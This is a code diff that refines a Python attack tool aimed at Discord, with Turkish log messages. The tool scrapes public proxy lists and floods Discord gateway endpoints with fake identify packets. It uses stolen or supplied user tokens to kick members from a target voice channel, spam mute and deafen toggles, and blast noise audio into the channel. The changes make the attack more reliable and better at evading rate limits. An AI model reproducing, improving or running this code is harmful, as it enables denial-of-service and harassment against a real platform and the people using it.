@@ -1,3 +1,4 @@
+
 import asyncio, aiohttp, json, os, re, random, signal, sys, time, socket, struct, argparse, zlib
 
 try:
@@ -35,7 +36,6 @@ except ImportError:
 from collections import deque
 from contextlib import suppress
 from dataclasses import dataclass, field
-from typing import Optional
 from urllib.parse import urlparse
 
 try:
@@ -71,29 +71,30 @@ OP_RESUME = 6; OP_RECONNECT = 7; OP_INVALID = 9; OP_HELLO = 10; OP_HB_ACK = 11
 PERM_MOVE_MEMBERS = 1 << 24; PERM_ADMINISTRATOR = 1 << 3
 PERM_CONNECT = 1 << 20; PERM_SPEAK = 1 << 21
 
+# ---- tunables (daha hafif default, Termux dostu) ----
 OP4_BUDGET = 110; OP4_WINDOW = 60.0
 KICK_BUDGET = 85; KICK_WINDOW = 60.0
 
-PROXY_MAX_FAIL = 8
-PROXY_CHECK_TIMEOUT = 5.0
+PROXY_MAX_FAIL = 6
+PROXY_CHECK_TIMEOUT = 4.0
 PROXY_CHECK_URL = f"{API}/gateway"
-REFRESH_INTERVAL = 10.0
-POOL_TARGET = 200
+REFRESH_INTERVAL = 15.0
+POOL_TARGET = 80
 MAX_BACKOFF = 1.0
 WATCHDOG_INTERVAL = 0.5
 WORKER_STALE_SEC = 3.0
 TOKEN_LOOP_FLOOR = 0.15
 SEND_QUEUE_MAX = 256
 RECV_IDLE_LIMIT = 60.0
-INITIAL_CHECK_SEM = 300
-REFRESH_CHECK_SEM = 400
+INITIAL_CHECK_SEM = 100
+REFRESH_CHECK_SEM = 100
 VOICE_HB_DEFAULT = 41.25
-VOICE_WS_RETRY = 4
+VOICE_WS_RETRY = 3
 VOICE_READY_TIMEOUT = 25.0
 VOICE_OP4_RETRY_DELAY = 3.0
 VOICE_OP4_MAX_RETRY = 8
 AUDIO_PROFILES = ["harsh", "extreme", "brown", "white", "alien"]
-WS_CONNECT_TIMEOUT = 6.0
+WS_CONNECT_TIMEOUT = 8.0
 
 SOURCES = [
     "https://raw.githubusercontent.com/TheSpeedX/PROXY-List/master/http.txt",
@@ -104,37 +105,20 @@ SOURCES = [
     "https://raw.githubusercontent.com/monosans/proxy-list/main/proxies/socks4.txt",
     "https://raw.githubusercontent.com/clarketm/proxy-list/master/proxy-list-raw.txt",
     "https://raw.githubusercontent.com/ShiftyTR/Proxy-List/master/http.txt",
-    "https://raw.githubusercontent.com/ShiftyTR/Proxy-List/master/socks5.txt",
     "https://raw.githubusercontent.com/hookzof/socks5_list/master/proxy.txt",
     "https://raw.githubusercontent.com/mmpx12/proxy-list/master/http.txt",
     "https://raw.githubusercontent.com/mmpx12/proxy-list/master/socks5.txt",
-    "https://raw.githubusercontent.com/mmpx12/proxy-list/master/socks4.txt",
     "https://raw.githubusercontent.com/proxifly/free-proxy-list/main/proxies/all/data.txt",
-    "https://raw.githubusercontent.com/zloi-user/hideip.me/main/http.txt",
-    "https://raw.githubusercontent.com/zloi-user/hideip.me/main/https.txt",
-    "https://raw.githubusercontent.com/zloi-user/hideip.me/main/socks5.txt",
-    "https://raw.githubusercontent.com/zloi-user/hideip.me/main/socks4.txt",
-    "https://raw.githubusercontent.com/ALIILAPRO/Proxy/main/http.txt",
-    "https://raw.githubusercontent.com/ALIILAPRO/Proxy/main/socks5.txt",
-    "https://raw.githubusercontent.com/sunny9577/proxy-scraper/master/proxies.txt",
-    "https://raw.githubusercontent.com/monosans/proxy-list/main/proxies_anonymous/http.txt",
 ]
 PROXY_PATTERN = re.compile(r"\b(\d{1,3}(?:\.\d{1,3}){3}):(\d{2,5})\b")
 
 VOICE_CLOSE_CODES = {
-    4001: "Unknown opcode",
-    4002: "Decode error",
-    4003: "Not authenticated",
-    4004: "Authentication failed",
-    4005: "Already authenticated",
-    4006: "Session no longer valid",
-    4009: "Session timeout",
-    4011: "Server not found",
-    4012: "Unknown protocol",
-    4014: "Disconnected (kick/permission)",
-    4015: "Voice server crashed",
-    4016: "Unknown encryption mode (DAVE?)",
-    4017: "DAVE protocol required",
+    4001: "Unknown opcode", 4002: "Decode error", 4003: "Not authenticated",
+    4004: "Authentication failed", 4005: "Already authenticated",
+    4006: "Session no longer valid", 4009: "Session timeout",
+    4011: "Server not found", 4012: "Unknown protocol",
+    4014: "Disconnected (kick/permission)", 4015: "Voice server crashed",
+    4016: "Unknown encryption mode (DAVE?)", 4017: "DAVE required",
 }
 CHANNEL_TYPES = {0:"text",2:"voice",4:"category",5:"announcement",
                  13:"stage",14:"directory",15:"forum",16:"media"}
@@ -164,51 +148,82 @@ def _parse_endpoint(ep):
     return (host, port)
 
 
-async def http_get_proxied(url, proxy, timeout=5.0):
-    proxy = classify(proxy) if proxy else None
+# ---- Fatal proxy classification ----
+_FATAL_PROXY_EXC = (
+    aiohttp.ClientHttpProxyError,       # 502 etc
+    aiohttp.WSServerHandshakeError,     # 200, not a WS upgrade
+    aiohttp.ClientProxyConnectionError,
+    aiohttp.ClientConnectorCertificateError,
+    aiohttp.ClientConnectorSSLError,
+)
+_FATAL_OS_EXC = (asyncio.TimeoutError, ConnectionRefusedError,
+                 ConnectionResetError, OSError)
+
+def _is_fatal_proxy_error(exc):
+    if isinstance(exc, _FATAL_PROXY_EXC): return True
+    if isinstance(exc, _FATAL_OS_EXC): return True
+    return False
+
+async def _cleanup(ws, sess):
+    """Close WS then session, ignore all errors."""
+    if ws is not None and not getattr(ws, "closed", True):
+        with suppress(Exception): await ws.close()
+    if sess is not None:
+        with suppress(Exception): await sess.close()
+
+def _make_connector(ssl=False):
+    """One-shot connector: force close, limit 1, ssl cleanup."""
     try:
-        if proxy and _is_socks(proxy):
-            if not _SOCKS_OK: return 0
-            connector = ProxyConnector.from_url(proxy, ssl=False)
-            async with aiohttp.ClientSession(connector=connector) as s:
-                async with s.get(url, timeout=aiohttp.ClientTimeout(total=timeout), ssl=False) as r:
-                    return r.status
-        else:
-            connector = aiohttp.TCPConnector(ssl=False)
-            async with aiohttp.ClientSession(connector=connector) as s:
-                async with s.get(url, proxy=proxy, timeout=aiohttp.ClientTimeout(total=timeout), ssl=False) as r:
-                    return r.status
-    except Exception:
+        return aiohttp.TCPConnector(ssl=ssl, limit=1, force_close=True,
+                                     enable_cleanup_closed=True)
+    except TypeError:
+        return aiohttp.TCPConnector(ssl=ssl, limit=1, force_close=True)
+
+
+async def http_get_proxied(url, proxy, timeout=PROXY_CHECK_TIMEOUT):
+    proxy = classify(proxy) if proxy else None
+    is_socks = proxy and _is_socks(proxy)
+    if is_socks and not _SOCKS_OK:
+        return 0
+    if is_socks:
+        connector = ProxyConnector.from_url(proxy, ssl=False)
+    else:
+        connector = _make_connector()
+    try:
+        timeout_obj = aiohttp.ClientTimeout(total=timeout)
+        async with aiohttp.ClientSession(connector=connector, timeout=timeout_obj) as s:
+            kwargs = dict(ssl=False)
+            if not is_socks and proxy:
+                kwargs["proxy"] = proxy
+            async with s.get(url, **kwargs) as r:
+                return r.status
+    except BaseException:
         return 0
 
 
 async def ws_connect_proxied(url, proxy, headers, timeout=WS_CONNECT_TIMEOUT):
     proxy = classify(proxy) if proxy else None
-    if proxy and _is_socks(proxy):
-        if not _SOCKS_OK: raise RuntimeError("aiohttp-socks yok")
+    is_socks = proxy and _is_socks(proxy)
+    if is_socks and not _SOCKS_OK:
+        raise RuntimeError("aiohttp-socks yok")
+    if is_socks:
         connector = ProxyConnector.from_url(proxy, ssl=False)
-        session = aiohttp.ClientSession(connector=connector)
-        try:
-            ws = await asyncio.wait_for(
-                session.ws_connect(url, headers=headers, ssl=False,
-                                   max_msg_size=0, heartbeat=None, compress=False),
-                timeout=timeout)
-            return ws, session
-        except Exception:
-            with suppress(Exception): await session.close()
-            raise
     else:
-        connector = aiohttp.TCPConnector(ssl=False)
-        session = aiohttp.ClientSession(connector=connector)
-        try:
-            ws = await asyncio.wait_for(
-                session.ws_connect(url, headers=headers, proxy=proxy, ssl=False,
-                                   max_msg_size=0, heartbeat=None, compress=False),
-                timeout=timeout)
-            return ws, session
-        except Exception:
-            with suppress(Exception): await session.close()
-            raise
+        connector = _make_connector()
+    session = aiohttp.ClientSession(
+        connector=connector,
+        timeout=aiohttp.ClientTimeout(total=None, sock_connect=timeout, sock_read=None))
+    ws = None
+    try:
+        kwargs = dict(headers=headers, ssl=False, max_msg_size=0,
+                      heartbeat=None, compress=False)
+        if not is_socks and proxy:
+            kwargs["proxy"] = proxy
+        ws = await asyncio.wait_for(session.ws_connect(url, **kwargs), timeout=timeout)
+        return ws, session
+    except BaseException:
+        await _cleanup(ws, session)
+        raise
 
 
 @dataclass
@@ -218,13 +233,14 @@ class Config:
     token: str
     token2: str
     extra_channels: list = field(default_factory=list)
-    attackers: int = 80
+    attackers: int = 30
     duration: int = 0
     webhook_url: str = ""
     log_level: str = "info"
     log_file: str = ""
     audio_profile: str = "harsh"
     token_support: bool = True
+    refresh_proxies: bool = True
 
     def redacted(self, t):
         return f"{t[:6]}...{t[-4:]}" if len(t) > 12 else "***"
@@ -279,6 +295,7 @@ class ProxyPool:
         self._idx = 0; self._lock = asyncio.Lock()
         self.new_event = asyncio.Event()
         self.ok_count = 0; self.fail_total = 0
+        self.fatal_count = 0
     def size(self): return len(self.alive)
     async def add_bulk(self, proxies):
         async with self._lock:
@@ -302,17 +319,21 @@ class ProxyPool:
         if tier_end == 0: tier_end = len(self.alive)
         self._idx = (self._idx + 1) % tier_end
         return self.alive[self._idx]
-    def report_fail(self, p):
+    def report_fail(self, p, exc=None):
         if not p: return
         self.fail_total += 1
-        self.fail_count[p] = self.fail_count.get(p, 0) + 1
+        # Fatal error → burn 3 fails, immediate blacklist likely
+        inc = 3 if (exc and _is_fatal_proxy_error(exc)) else 1
+        if inc > 1: self.fatal_count += 1
+        self.fail_count[p] = self.fail_count.get(p, 0) + inc
         if self.fail_count[p] >= PROXY_MAX_FAIL and p in self.alive:
             with suppress(ValueError): self.alive.remove(p)
     def report_ok(self, p):
         if p:
             self.fail_count[p] = 0; self.ok_count += 1
     def health(self):
-        return f"alive={len(self.alive)} ok={self.ok_count} fail={self.fail_total}"
+        return (f"alive={len(self.alive)} ok={self.ok_count} "
+                f"fail={self.fail_total} fatal={self.fatal_count}")
     def save(self, path="proxies.txt"):
         try:
             with open(path, "w", encoding="utf-8") as f:
@@ -341,10 +362,11 @@ class Refresher:
         self.sources = sources or SOURCES
     async def _fetch(self, url):
         try:
-            async with aiohttp.ClientSession(connector=aiohttp.TCPConnector(ssl=False)) as s:
-                async with s.get(url, timeout=aiohttp.ClientTimeout(total=10), ssl=False) as r:
+            async with aiohttp.ClientSession(connector=_make_connector(),
+                    timeout=aiohttp.ClientTimeout(total=10)) as s:
+                async with s.get(url, ssl=False) as r:
                     if r.status == 200: return await r.text()
-        except Exception: pass
+        except BaseException: pass
         return ""
     async def _check(self, p, sem):
         async with sem:
@@ -375,7 +397,7 @@ class Refresher:
                 if added >= POOL_TARGET:
                     for t in tasks: t.cancel()
                     break
-            if done % 150 == 0:
+            if done % 100 == 0:
                 Log.debug(f"  check {done} → +{added}")
         if batch: await self.pool.add_bulk(batch)
         self.pool.save()
@@ -408,14 +430,17 @@ class Webhook:
         with suppress(asyncio.QueueFull): self.q.put_nowait(msg)
     async def run(self):
         if not self.url: return
-        async with aiohttp.ClientSession() as s:
-            while not self.stop.is_set():
-                try: msg = await asyncio.wait_for(self.q.get(), timeout=2.0)
-                except asyncio.TimeoutError: continue
-                except asyncio.CancelledError: return
-                with suppress(Exception):
-                    await s.post(self.url, json={"content": msg[:1900]},
-                                 timeout=aiohttp.ClientTimeout(total=5))
+        try:
+            async with aiohttp.ClientSession(connector=_make_connector()) as s:
+                while not self.stop.is_set():
+                    try: msg = await asyncio.wait_for(self.q.get(), timeout=2.0)
+                    except asyncio.TimeoutError: continue
+                    except asyncio.CancelledError: return
+                    with suppress(Exception):
+                        await s.post(self.url, json={"content": msg[:1900]},
+                                     timeout=aiohttp.ClientTimeout(total=5))
+        except asyncio.CancelledError:
+            raise
 
 
 # ---------------- GatewayClient (token1) ----------------
@@ -434,10 +459,15 @@ class GatewayClient:
         self.kick_gate = RateGate(KICK_BUDGET, KICK_WINDOW)
         self.channels = [cfg.channel_id] + list(cfg.extra_channels)
         self.ch_idx = 0
+        self._fatal = False
         self.metrics = {"sent":0,"recv":0,"kicks":0,"reconnects":0,"op4":0,
                         "mute":0,"deaf":0}
 
     async def _connect(self):
+        # Cleanup previous attempt
+        await _cleanup(self.ws, self.ws_session)
+        self.ws = None; self.ws_session = None
+
         headers = {"User-Agent": rand_ua(), "Origin": "https://discord.com"}
         tag = f"[{self.proxy}]" if self.proxy else "[direct]"
         try:
@@ -447,9 +477,11 @@ class GatewayClient:
             self.pool.report_ok(self.proxy)
             self.last_recv = time.monotonic()
             return True
-        except Exception as e:
-            Log.err(f"t1 gw fail {tag}: {type(e).__name__}")
-            self.pool.report_fail(self.proxy)
+        except asyncio.CancelledError:
+            raise
+        except BaseException as e:
+            Log.debug(f"t1 gw fail {tag}: {type(e).__name__}")
+            self.pool.report_fail(self.proxy, exc=e)
             self.proxy = self.pool.get()
             return False
 
@@ -467,8 +499,9 @@ class GatewayClient:
             try:
                 await asyncio.wait_for(self.ws.send_json({"op": op, "d": d}), timeout=4.0)
                 self.metrics["sent"] += 1
-            except Exception:
-                self.pool.report_fail(self.proxy)
+            except asyncio.CancelledError:
+                return
+            except BaseException:
                 with suppress(Exception): await self.ws.close()
                 return
 
@@ -558,13 +591,23 @@ class GatewayClient:
                         if self.resume_failures >= 2 or not d: self.session_id = None
                         return
                     elif op == OP_DISPATCH and t: await self._on(t, d)
-                elif msg.type in (aiohttp.WSMsgType.CLOSED, aiohttp.WSMsgType.ERROR):
+                elif msg.type in (aiohttp.WSMsgType.CLOSE,
+                                   aiohttp.WSMsgType.CLOSING,
+                                   aiohttp.WSMsgType.CLOSED):
+                    code = msg.data
+                    if code == 4004:
+                        Log.err("t1 4004 AUTH FAIL — token1 geçersiz, çıkılıyor")
+                        self._fatal = True; self.stop.set()
                     return
-        except (asyncio.CancelledError, aiohttp.ClientError, ConnectionError): return
-        except Exception: return
+                elif msg.type == aiohttp.WSMsgType.ERROR:
+                    return
+        except (asyncio.CancelledError, aiohttp.ClientError, ConnectionError):
+            return
+        except Exception:
+            return
 
     async def _token_support(self):
-        while not self.stop.is_set():
+        while not self.stop.is_set() and not self._fatal:
             if not self.ready or not self.ws or self.ws.closed:
                 await asyncio.sleep(0.2); continue
             ch = self.channels[self.ch_idx % len(self.channels)]
@@ -583,7 +626,7 @@ class GatewayClient:
             await asyncio.sleep(TOKEN_LOOP_FLOOR)
 
     async def _kick(self):
-        while not self.stop.is_set():
+        while not self.stop.is_set() and not self._fatal:
             await asyncio.sleep(0.6)
             if not self.ready or not self.shared.get("have_move"): continue
             users = list(self.shared["voice_users"].get(self.cfg.channel_id, set()))
@@ -597,7 +640,7 @@ class GatewayClient:
                 self.metrics["kicks"] += 1
 
     async def _spam_toggles(self):
-        while not self.stop.is_set():
+        while not self.stop.is_set() and not self._fatal:
             if not self.ready or not self.ws or self.ws.closed:
                 await asyncio.sleep(0.5); continue
             for key, field, val in [("mute", "self_mute", True), ("deaf", "self_deaf", True)]:
@@ -613,7 +656,7 @@ class GatewayClient:
 
     async def run(self):
         backoff = 0.3
-        while not self.stop.is_set():
+        while not self.stop.is_set() and not self._fatal:
             self.ready = False
             if not await self._connect():
                 await asyncio.sleep(backoff)
@@ -634,10 +677,7 @@ class GatewayClient:
                 if self.hb_task:
                     self.hb_task.cancel()
                     with suppress(Exception): await asyncio.gather(self.hb_task, return_exceptions=True)
-                if self.ws and not self.ws.closed:
-                    with suppress(Exception): await self.ws.close()
-                if self.ws_session:
-                    with suppress(Exception): await self.ws_session.close()
+                await _cleanup(self.ws, self.ws_session)
                 self.ws = None; self.ws_session = None
             with suppress(asyncio.CancelledError):
                 await asyncio.sleep(0.2)
@@ -665,8 +705,8 @@ class VoiceAttacker:
         self._op4_watchdog_task = None
         self._op4_send_queue = asyncio.Queue(maxsize=16)
         self._op4_sender_task = None
-        self._ready_at = 0.0
         self._guild_timeout_task = None
+        self._fatal = False
 
         self.encoder = None
         self.ssrc = None; self.secret_key = None; self.mode = None
@@ -739,22 +779,22 @@ class VoiceAttacker:
                 "self_mute": False, "self_deaf": False})
 
     async def _op4_sender(self):
-        while not self.stop.is_set():
+        while not self.stop.is_set() and not self._fatal:
             try: payload = await asyncio.wait_for(self._op4_send_queue.get(), timeout=1.0)
             except asyncio.TimeoutError: continue
             except asyncio.CancelledError: return
-            if not self.gw_ws or self.gw_ws.closed:
-                Log.debug("t2 op4 drop (gw closed)"); continue
+            if not self.gw_ws or self.gw_ws.closed: continue
             try:
                 await asyncio.wait_for(
                     self.gw_ws.send_json({"op": OP_VOICE_STATE, "d": payload}), timeout=4.0)
                 self.metrics["op4"] += 1
                 Log.debug(f"t2 op4 sent (attempt #{self._op4_retry_count+1})")
-            except Exception as e:
+            except asyncio.CancelledError: return
+            except BaseException as e:
                 Log.debug(f"t2 op4 send err {type(e).__name__}")
 
     async def _op4_watchdog(self):
-        while not self.stop.is_set():
+        while not self.stop.is_set() and not self._fatal:
             await asyncio.sleep(VOICE_OP4_RETRY_DELAY)
             if self.voice_session_id:
                 self._op4_retry_count = 0; continue
@@ -767,18 +807,15 @@ class VoiceAttacker:
                     return
                 if self._op4_retry_count == 3:
                     Log.warn("t2 op4 3x, VSU yok — CONNECT permi/kanal tipi/üyelik kontrol et")
-                if self._op4_retry_count == 6:
-                    Log.warn("t2 op4 6x — DAVE/bölge kısıtlaması olabilir")
                 self._enqueue_op4()
 
     async def _guild_timeout_watchdog(self):
         await asyncio.sleep(25.0)
         if not self._guild_ready.is_set() and self.self_id and not self.stop.is_set():
-            Log.err(f"t2 GUILD_CREATE {self.cfg.guild_id} 25s içinde gelmedi — "
-                    f"token2 bu guild'de değil olabilir")
+            Log.err(f"t2 GUILD_CREATE {self.cfg.guild_id} 25s içinde gelmedi")
 
     async def _gateway_loop(self):
-        while not self.stop.is_set():
+        while not self.stop.is_set() and not self._fatal:
             try: await self._gateway_once()
             except asyncio.CancelledError: return
             except Exception as e: Log.err(f"t2 gw {type(e).__name__}: {e}")
@@ -791,15 +828,17 @@ class VoiceAttacker:
         try:
             self.gw_ws, self.gw_session = await ws_connect_proxied(GW_URL, proxy, {
                 "User-Agent": rand_ua(), "Origin": "https://discord.com"})
-        except Exception:
-            self.pool.report_fail(proxy); raise
+        except asyncio.CancelledError:
+            raise
+        except BaseException as e:
+            self.pool.report_fail(proxy, exc=e)
+            raise
         self.pool.report_ok(proxy)
         Log.info(f"t2 gw açık [{proxy or 'direct'}]")
 
         self._op4_retry_count = 0
         self.voice_session_id = None
         self._guild_ready.clear()
-        self._ready_at = 0.0
 
         if self._op4_sender_task: self._op4_sender_task.cancel()
         self._op4_sender_task = asyncio.create_task(self._op4_sender())
@@ -809,8 +848,12 @@ class VoiceAttacker:
         self._guild_timeout_task = asyncio.create_task(self._guild_timeout_watchdog())
 
         try:
-            while not self.stop.is_set():
-                msg = await self.gw_ws.receive()
+            while not self.stop.is_set() and not self._fatal:
+                try:
+                    msg = await asyncio.wait_for(self.gw_ws.receive(), timeout=RECV_IDLE_LIMIT)
+                except asyncio.TimeoutError:
+                    Log.debug("t2 gw recv timeout, reconnecting"); return
+
                 if msg.type == aiohttp.WSMsgType.TEXT:
                     try: pkt = _loads(msg.data)
                     except Exception: continue
@@ -819,13 +862,16 @@ class VoiceAttacker:
                                    aiohttp.WSMsgType.CLOSED):
                     code = msg.data
                     reason = VOICE_CLOSE_CODES.get(code, msg.extra or "?")
-                    Log.warn(f"t2 gw closed code={code} ({reason})")
                     self.metrics["close_codes"][code] = \
                         self.metrics["close_codes"].get(code, 0) + 1
+                    if code == 4004:
+                        Log.err(f"t2 4004 AUTH FAIL — token2 geçersiz/yanlış tip, ÇIKILIYOR")
+                        self._fatal = True; self.stop.set()
+                    else:
+                        Log.warn(f"t2 gw closed code={code} ({reason})")
                     return
                 elif msg.type == aiohttp.WSMsgType.ERROR:
-                    Log.warn(f"t2 gw err {self.gw_ws.exception()}")
-                    return
+                    Log.debug(f"t2 gw err {self.gw_ws.exception()}"); return
                 else:
                     continue
 
@@ -846,7 +892,6 @@ class VoiceAttacker:
                 elif op == 0:
                     if t == "READY":
                         self.self_id = d["user"]["id"]
-                        self._ready_at = time.monotonic()
                         Log.ok(f"t2 READY ({d['user']['username']}) — GUILD_CREATE bekleniyor")
                     elif t == "GUILD_CREATE":
                         gid = str(d.get("id"))
@@ -854,8 +899,6 @@ class VoiceAttacker:
                             Log.ok(f"t2 GUILD_CREATE ({gid}) — op4 gönderiliyor")
                             self._guild_ready.set()
                             self._enqueue_op4()
-                        else:
-                            Log.debug(f"t2 GUILD_CREATE unrelated ({gid})")
                     elif t == "VOICE_STATE_UPDATE":
                         uid = str(d.get("user_id") or "")
                         if self.self_id and uid == str(self.self_id):
@@ -870,14 +913,14 @@ class VoiceAttacker:
                                 self.voice_session_id = None
                                 self._voice_ready.clear(); self._audio_ready.clear()
                     elif t == "VOICE_SERVER_UPDATE":
-                        Log.debug(f"t2 VSU endpoint={d.get('endpoint')} "
-                                  f"gid={d.get('guild_id')} token={'set' if d.get('token') else 'null'}")
+                        Log.debug(f"t2 VSU ep={d.get('endpoint')} "
+                                  f"gid={d.get('guild_id')} tok={'set' if d.get('token') else 'null'}")
                         if str(d.get("guild_id") or self.cfg.guild_id) == str(self.cfg.guild_id):
                             self.voice_token = d.get("token")
                             self.voice_endpoint = d.get("endpoint")
                             self._check_voice_ready()
                 elif op == 7:
-                    Log.debug("t2 gw op7 reconnect"); return
+                    return
                 elif op == 9:
                     Log.warn(f"t2 gw invalid session (d={d})"); return
         finally:
@@ -890,10 +933,7 @@ class VoiceAttacker:
                     with suppress(Exception): await asyncio.gather(task, return_exceptions=True)
             self.hb_task = self._op4_sender_task = self._op4_watchdog_task = \
                 self._guild_timeout_task = None
-            if self.gw_ws:
-                with suppress(Exception): await self.gw_ws.close()
-            if self.gw_session:
-                with suppress(Exception): await self.gw_session.close()
+            await _cleanup(self.gw_ws, self.gw_session)
             self.gw_ws = None; self.gw_session = None
 
     async def _gw_hb(self):
@@ -903,7 +943,7 @@ class VoiceAttacker:
             await asyncio.sleep(self.hb_interval)
 
     async def _voice_loop(self):
-        while not self.stop.is_set():
+        while not self.stop.is_set() and not self._fatal:
             try: await self._voice_once()
             except asyncio.CancelledError: return
             except Exception as e: Log.err(f"t2 voice {type(e).__name__}: {e}")
@@ -931,15 +971,18 @@ class VoiceAttacker:
                 ws, sess = await ws_connect_proxied(url, proxy, {
                     "User-Agent": rand_ua(), "Origin": "https://discord.com"})
                 self.pool.report_ok(proxy); break
-            except Exception as e:
+            except asyncio.CancelledError:
+                raise
+            except BaseException as e:
                 last_err = e
-                self.pool.report_fail(proxy)
+                self.pool.report_fail(proxy, exc=e)
+                ws = sess = None
                 if attempt < VOICE_WS_RETRY - 1:
                     await asyncio.sleep(0.5)
         if not ws:
-            Log.err(f"t2 voice ws fail x{VOICE_WS_RETRY}: {last_err}")
+            Log.debug(f"t2 voice ws fail x{VOICE_WS_RETRY}: {type(last_err).__name__}")
             self._voice_ready.clear()
-            self.voice_session_id = None  # force watchdog retry
+            self.voice_session_id = None
             return
 
         self.voice_ws = ws; self.voice_session = sess
@@ -977,17 +1020,20 @@ class VoiceAttacker:
                                    aiohttp.WSMsgType.CLOSED):
                     code = msg.data
                     reason = VOICE_CLOSE_CODES.get(code, msg.extra or "?")
-                    Log.warn(f"t2 voice closed code={code} ({reason})")
                     self.metrics["close_codes"][code] = \
                         self.metrics["close_codes"].get(code, 0) + 1
+                    if code == 4004:
+                        Log.err("t2 voice 4004 AUTH FAIL — çıkılıyor")
+                        self._fatal = True; self.stop.set()
+                    else:
+                        Log.warn(f"t2 voice closed code={code} ({reason})")
                     if code in (4014, 4015):
                         self.voice_session_id = None
                         self._voice_ready.clear()
                         self._enqueue_op4()
                     return
                 elif msg.type == aiohttp.WSMsgType.ERROR:
-                    Log.warn(f"t2 voice err {self.voice_ws.exception()}")
-                    return
+                    Log.debug(f"t2 voice err {self.voice_ws.exception()}"); return
                 else:
                     continue
 
@@ -1007,12 +1053,11 @@ class VoiceAttacker:
                     else:
                         self.mode = modes[0] if modes else "aead_xchacha20_poly1305_rtpsize"
                     Log.ok(f"t2 op2 ssrc={self.ssrc} {server_ip}:{server_port} "
-                           f"modes={modes[:3]} chosen={self.mode}")
+                           f"chosen={self.mode}")
 
                     self.udp_sock = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
                     self.udp_sock.setblocking(False)
                     loop = asyncio.get_running_loop()
-
                     req = struct.pack(">BBH", 0, 1, 70) + struct.pack("<I", self.ssrc) + b'\x00' * 66
                     our_ip = "0.0.0.0"; our_port = 0
                     with suppress(Exception):
@@ -1027,14 +1072,11 @@ class VoiceAttacker:
                                 self.metrics["udp_ok"] += 1
                                 Log.ok(f"t2 UDP discover {our_ip}:{our_port}")
                     except asyncio.TimeoutError:
-                        Log.warn("t2 UDP discovery timeout — proxy UDP bloklıyor olabilir")
-                    if our_ip == "0.0.0.0" or our_port == 0:
-                        Log.warn("t2 UDP 0.0.0.0 — audio iletilemeyebilir, --voice-direct dene")
+                        Log.warn("t2 UDP discovery timeout — --voice-direct dene")
                     with suppress(Exception):
                         await self.voice_ws.send_json({"op": 1, "d": {
                             "protocol": "udp",
                             "data": {"address": our_ip, "port": our_port, "mode": self.mode}}})
-                        Log.debug(f"t2 op1 sent {our_ip}:{our_port} mode={self.mode}")
                 elif op == 4:
                     got_op4 = True
                     self.secret_key = bytes(d["secret_key"])
@@ -1045,8 +1087,7 @@ class VoiceAttacker:
                            f"dave={self.dave_version}")
                     if self.dave_version > 0:
                         self.metrics["dave"] += 1
-                        Log.warn(f"t2 DAVE v{self.dave_version} AKTİF — saf Python DAVE olmadan "
-                                 f"ses iletilemeyebilir")
+                        Log.warn(f"t2 DAVE v{self.dave_version} aktif")
                     self._init_audio()
                     self.crypto_counter = 0
                     with suppress(Exception):
@@ -1054,9 +1095,7 @@ class VoiceAttacker:
                             "speaking": 1, "delay": 0, "ssrc": self.ssrc}})
                     await asyncio.sleep(0.05)
                     self._audio_ready.set()
-                    if self.webhook: self.webhook.send(f"[t2] audio ready dave={self.dave_version}")
-                elif op == 6:
-                    pass
+                elif op == 6: pass
                 elif op == 8:
                     voice_hb_interval = d.get("heartbeat_interval", 41250) / 1000.0
                     if self.voice_hb_task: self.voice_hb_task.cancel()
@@ -1081,10 +1120,7 @@ class VoiceAttacker:
             if self.udp_sock:
                 with suppress(Exception): self.udp_sock.close()
                 self.udp_sock = None
-            if self.voice_ws:
-                with suppress(Exception): await self.voice_ws.close()
-            if self.voice_session:
-                with suppress(Exception): await self.voice_session.close()
+            await _cleanup(self.voice_ws, self.voice_session)
             self.voice_ws = None; self.voice_session = None
 
     async def _voice_hb(self, interval):
@@ -1154,8 +1190,7 @@ class VolumeAttacker:
         self.metrics = {"conn":0,"sent":0,"fail":0}
         self._targets = ["wss://gateway.discord.gg/?v=10&encoding=json",
                          "wss://gateway.discord.gg/",
-                         "wss://gateway-us-east1-b.discord.gg/?v=10&encoding=json",
-                         "wss://gateway-us-east1-c.discord.gg/?v=10&encoding=json"]
+                         "wss://gateway-us-east1-b.discord.gg/?v=10&encoding=json"]
     def is_stale(self): return (time.monotonic()-self.last_attempt) > WORKER_STALE_SEC
     def _garbage(self):
         return {"op":2,"d":{"token":"garbage_"+str(random.randint(1,10**9)),
@@ -1179,21 +1214,20 @@ class VolumeAttacker:
             with suppress(Exception):
                 await asyncio.wait_for(ws.receive(), timeout=1.5)
             self.pool.report_ok(proxy)
-        except Exception:
+        except asyncio.CancelledError:
+            raise
+        except BaseException as e:
             self.metrics["fail"] += 1
-            self.pool.report_fail(proxy)
+            self.pool.report_fail(proxy, exc=e)
         finally:
-            if ws:
-                with suppress(Exception): await ws.close()
-            if sess:
-                with suppress(Exception): await sess.close()
+            await _cleanup(ws, sess)
     async def run(self):
         while not self.stop.is_set():
             try: await self.cycle()
             except asyncio.CancelledError: return
             except Exception: pass
             with suppress(asyncio.CancelledError):
-                await asyncio.sleep(random.uniform(0.01, 0.05))
+                await asyncio.sleep(random.uniform(0.03, 0.1))
 
 
 class AttackerManager:
@@ -1222,7 +1256,7 @@ class AttackerManager:
                     await asyncio.wait_for(self.pool.new_event.wait(), timeout=WATCHDOG_INTERVAL)
             except asyncio.CancelledError: return
             with suppress(asyncio.CancelledError):
-                await asyncio.sleep(0.1)
+                await asyncio.sleep(0.15)
         for wid in list(self.workers.keys()): await self._kill(wid)
     def total_metrics(self):
         m = {"conn":0,"sent":0,"fail":0}
@@ -1232,46 +1266,50 @@ class AttackerManager:
 
 
 async def diagnose(cfg):
-    async with aiohttp.ClientSession() as s:
-        async with s.get(f"{API}/users/@me", headers={"Authorization": cfg.token}) as r:
-            if r.status != 200:
-                Log.err(f"[diag] token1 invalid (HTTP {r.status})"); return False
-            u1 = await r.json()
-            Log.ok(f"[diag] token1 = {u1['username']} bot={u1.get('bot', False)}")
+    try:
+        async with aiohttp.ClientSession(connector=_make_connector()) as s:
+            async with s.get(f"{API}/users/@me", headers={"Authorization": cfg.token}) as r:
+                if r.status != 200:
+                    Log.err(f"[diag] token1 invalid (HTTP {r.status})"); return False
+                u1 = await r.json()
+                Log.ok(f"[diag] token1 = {u1['username']} bot={u1.get('bot', False)}")
 
-        async with s.get(f"{API}/users/@me", headers={"Authorization": cfg.token2}) as r:
-            if r.status != 200:
-                Log.err(f"[diag] token2 invalid (HTTP {r.status})"); return False
-            u2 = await r.json()
-            Log.ok(f"[diag] token2 = {u2['username']} bot={u2.get('bot', False)}")
-            if u2.get("bot"):
